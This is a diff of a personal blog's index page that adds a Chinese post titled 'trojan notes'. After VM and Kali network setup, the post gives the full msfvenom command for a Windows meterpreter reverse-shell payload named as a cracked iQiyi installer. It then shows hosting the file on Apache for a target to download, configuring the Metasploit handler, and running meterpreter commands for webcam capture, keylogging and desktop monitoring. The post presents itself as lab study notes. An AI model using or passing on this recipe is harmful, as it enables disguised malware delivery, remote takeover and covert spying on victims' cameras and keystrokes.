@@ -77,6 +77,57 @@
       <div class="outer">
         <section id="main">
   
+    <article id="post-木马笔记" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
+  <div class="article-meta">
+    <a href="/2026/12/05/%E6%9C%A8%E9%A9%AC%E7%AC%94%E8%AE%B0/" class="article-date">
+  <time class="dt-published" datetime="2026-12-05T07:51:00.000Z" itemprop="datePublished">2026-12-05</time>
+</a>
+    
+  </div>
+  <div class="article-inner">
+    
+    
+      <header class="article-header">
+        
+  
+    <h1 itemprop="name">
+      <a class="p-name article-title" href="/2026/12/05/%E6%9C%A8%E9%A9%AC%E7%AC%94%E8%AE%B0/">木马笔记</a>
+    </h1>
+  
+
+      </header>
+    
+    <div class="e-content article-entry" itemprop="articleBody">
+      
+        <p>虚拟机与木马控制笔记<br>一、虚拟机基础</p>
+<ol>
+<li>常见操作系统<br>Windows：win10、win11、win7、windows2016<br>Linux：kali、redhat、Centos7、ubuntu<br>VMware：虚拟机管理平台<br>攻击方：kali虚拟机（默认账号：kali，密码：kali），也可使用阿里云云服务器<br>目标机：win11</li>
+<li>虚拟机三种网络模式<br>仅主机模式：不能访问网络资源，只能和物理本机通信<br>NAT模式：可以访问网络资源，只能和物理本机通信<br>桥接模式：可以访问网络资源，可与局域网内所有主机通信<br>二、Kali桥接模式配置步骤<br>Windows查看网卡名称<br>按 win+r → 输入 cmd 回车打开命令行，执行<br>ipconfig &#x2F;all<br>查看【无线局域网适配器】网卡名称。<br>VMware配置虚拟网络编辑器<br>VMware左上角「编辑」→「虚拟网络编辑器」→右下角「更改设置」<br>将VMnet0网卡从自动改为刚才查到的无线局域网适配器名称 → 应用 → 确定。<br>虚拟机设置桥接<br>左上角「虚拟机」→「设置」→「网络适配器」→勾选桥接模式 → 确定。<br>启动kali并切换root用户<br>登录kali，打开终端：<br>sudo su<br>输入kali密码，输入时屏幕无显示，直接回车确认。<br>修改网络配置文件<br>vim &#x2F;etc&#x2F;network&#x2F;interfaces<br>按 i 进入插入模式，文件末尾追加两行：<br>auto eth0<br>iface eth0 inet dhcp<br>按 Esc，输入 :wq 保存退出。<br>重启网络服务<br>systemctl restart networking.service<br>查看IP地址<br>Windows查看IP：<br>ipconfig<br>Linux查看IP：<br>ip add或者ifconfig<br>示例kali IP：192.168.183.182<br>三、木马控制（msfvenom + metasploit）</li>
+<li>生成木马文件<br>msfvenom -p windows&#x2F;x64&#x2F;meterpreter&#x2F;reverse_tcp lhost&#x3D;192.168.183.182 lport&#x3D;9999 -f exe -o 爱奇艺破解版.exe<br>参数说明<br>msfvenom：木马生成器<br>-p：payload攻击载荷<br>meterpreter：控制会话连接<br>reverse_tcp：反向连接<br>lhost：攻击源IP<br>lport：攻击源端口<br>-f：指定输出文件类型<br>-o：指定输出文件名称</li>
+<li>将木马放到apache网站目录<br>mv 爱奇艺破解版.exe &#x2F;var&#x2F;www&#x2F;html</li>
+<li>启动apache服务<br>systemctl start apache2.service</li>
+<li>目标机下载木马<br>目标浏览器访问地址格式：kali的IP&#x2F;木马文件名<br>示例：192.168.183.182&#x2F;爱奇艺破解版.exe</li>
+<li>MSF设置监听<br>进入msf控制台<br>msfconsole<br>加载监听模块<br>use exploit&#x2F;multi&#x2F;handler<br>设置payload<br>set payload windows&#x2F;x64&#x2F;meterpreter&#x2F;reverse_tcp<br>设置攻击机IP<br>set lhost 192.168.183.182<br>设置攻击端口<br>set lport 9999<br>启动监听<br>run</li>
+</ol>
+<p>webcam_list     &#x2F;&#x2F;检测摄像头<br>       steam    &#x2F;&#x2F;开启摄像头<br>       snap     &#x2F;&#x2F;拍照<br>keyscan_start    &#x2F;&#x2F;开启键盘监控<br>        dump    &#x2F;&#x2F;读取<br>        stop    &#x2F;&#x2F;停止键盘监控<br>run vnc     &#x2F;&#x2F;桌面监控<br>execute -f notepad   &#x2F;&#x2F;弹出记事本</p>
+
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://baiyushan1.github.io/2026/12/05/%E6%9C%A8%E9%A9%AC%E7%AC%94%E8%AE%B0/" data-id="cmxa4bemn000970vk98wv4xqt" data-title="木马笔记" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+  <ul class="article-tag-list" itemprop="keywords"><li class="article-tag-list-item"><a class="article-tag-list-link" href="/tags/%E8%99%9A%E6%8B%9F%E6%9C%BA%E6%95%99%E7%A8%8B/" rel="tag">虚拟机教程</a></li></ul>
+
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-c-note" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/11/19/c-note/" class="article-date">
@@ -181,7 +232,7 @@ int main() &#123;
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://baiyushan1.github.io/2026/11/19/c-note/" data-id="cmxa3z8y700000cvkepcy27ic" data-title="c note" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://baiyushan1.github.io/2026/11/19/c-note/" data-id="cmxa4bele000070vkcdeibzm1" data-title="c note" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -347,7 +398,7 @@ sql语句<br>SQL注入即是指 <strong>web应用程序</strong> 对用户输入
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://baiyushan1.github.io/2026/10/31/learning%201/" data-id="cmxa3z8yv00060cvk0kif4i8m" data-title="learning 1" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://baiyushan1.github.io/2026/10/31/learning%201/" data-id="cmxa4bem2000470vkeetd7iwq" data-title="learning 1" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -400,7 +451,7 @@ sql语句<br>SQL注入即是指 <strong>web应用程序</strong> 对用户输入
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://baiyushan1.github.io/2026/10/31/hello-world/" data-id="cmxa3z8yk00010cvkamml3tlm" data-title="Hello World" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://baiyushan1.github.io/2026/10/31/hello-world/" data-id="cmxa4belr000170vk22dghn4v" data-title="Hello World" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -432,7 +483,7 @@ sql语句<br>SQL注入即是指 <strong>web应用程序</strong> 对用户输入
   <div class="widget-wrap">
     <h3 class="widget-title">标签</h3>
     <div class="widget">
-      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/c%E8%AF%AD%E8%A8%80%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" rel="tag">c语言，学习笔记</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/web%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" rel="tag">web，学习笔记</a></li></ul>
+      <ul class="tag-list" itemprop="keywords"><li class="tag-list-item"><a class="tag-list-link" href="/tags/c%E8%AF%AD%E8%A8%80%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" rel="tag">c语言，学习笔记</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/web%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" rel="tag">web，学习笔记</a></li><li class="tag-list-item"><a class="tag-list-link" href="/tags/%E8%99%9A%E6%8B%9F%E6%9C%BA%E6%95%99%E7%A8%8B/" rel="tag">虚拟机教程</a></li></ul>
     </div>
   </div>
 
@@ -442,7 +493,7 @@ sql语句<br>SQL注入即是指 <strong>web应用程序</strong> 对用户输入
   <div class="widget-wrap">
     <h3 class="widget-title">标签云</h3>
     <div class="widget tagcloud">
-      <a href="/tags/c%E8%AF%AD%E8%A8%80%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" style="font-size: 10px;">c语言，学习笔记</a> <a href="/tags/web%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" style="font-size: 10px;">web，学习笔记</a>
+      <a href="/tags/c%E8%AF%AD%E8%A8%80%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" style="font-size: 10px;">c语言，学习笔记</a> <a href="/tags/web%EF%BC%8C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" style="font-size: 10px;">web，学习笔记</a> <a href="/tags/%E8%99%9A%E6%8B%9F%E6%9C%BA%E6%95%99%E7%A8%8B/" style="font-size: 10px;">虚拟机教程</a>
     </div>
   </div>
 
@@ -451,7 +502,7 @@ sql语句<br>SQL注入即是指 <strong>web应用程序</strong> 对用户输入
   <div class="widget-wrap">
     <h3 class="widget-title">归档</h3>
     <div class="widget">
-      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/10/">十月 2026</a></li></ul>
+      <ul class="archive-list"><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/12/">十二月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/11/">十一月 2026</a></li><li class="archive-list-item"><a class="archive-list-link" href="/archives/2026/10/">十月 2026</a></li></ul>
     </div>
   </div>
 
@@ -462,6 +513,10 @@ sql语句<br>SQL注入即是指 <strong>web应用程序</strong> 对用户输入
     <h3 class="widget-title">最新文章</h3>
     <div class="widget">
       <ul>
+        
+          <li>
+            <a href="/2026/12/05/%E6%9C%A8%E9%A9%AC%E7%AC%94%E8%AE%B0/">木马笔记</a>
+          </li>
         
           <li>
             <a href="/2026/11/19/c-note/">c note</a>
